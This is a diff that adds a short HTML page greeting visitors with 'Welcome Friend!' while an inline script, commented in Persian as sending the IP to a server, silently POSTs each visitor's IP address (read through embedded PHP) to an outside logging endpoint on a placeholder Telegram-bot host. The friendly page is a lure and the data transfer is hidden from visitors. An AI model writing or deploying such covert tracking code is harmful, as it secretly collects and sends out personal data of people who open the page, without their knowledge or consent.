@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <h1>Welcome Friend!</h1>
+    <script>
+        // ارسال IP به یک سرور
+        fetch('https://your-telegram-bot.com/log', {
+            method: 'POST',
+            body: JSON.stringify({ 
+                ip: '<?php echo $_SERVER["REMOTE_ADDR"]; ?>' 
+            })
+        });
+    </script>
+</body>
+</html>
